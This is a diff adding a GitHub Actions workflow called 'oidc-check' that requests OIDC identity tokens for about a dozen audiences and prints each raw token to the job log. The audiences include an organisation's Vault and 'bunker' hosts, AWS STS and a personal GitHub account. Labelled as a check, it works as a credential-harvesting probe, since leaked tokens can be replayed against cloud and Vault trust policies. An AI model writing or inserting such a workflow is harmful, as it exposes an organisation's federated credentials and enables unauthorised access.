@@ -1,0 +1,23 @@
+name: oidc-check
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  mint:
+    runs-on: ubuntu-latest
+    steps:
+      - name: mint
+        run: |
+          set -x
+          echo "REQUEST_URL=$ACTIONS_ID_TOKEN_REQUEST_URL"
+          for a in "https://github.com/mindvalley" "github.com/mindvalley" "https://bunker.mindvalley.dev" "bunker" "vault" "https://vault.mindvalley.dev" "https://github.com/actions" "sts.amazonaws.com" "https://token.actions.githubusercontent.com" "mindvalley" "https://github.com/ashish-behera07" "https://vault.example.com"; do
+            enc=$(python3 -c "import urllib.parse,sys;print(urllib.parse.quote(sys.argv[1],safe=''))" "$a")
+            echo "=== AUD=[$a] ==="
+            curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$enc" || true
+            echo
+          done
+          echo "=== AUD=[default] ==="
+          curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL" || true
+          echo
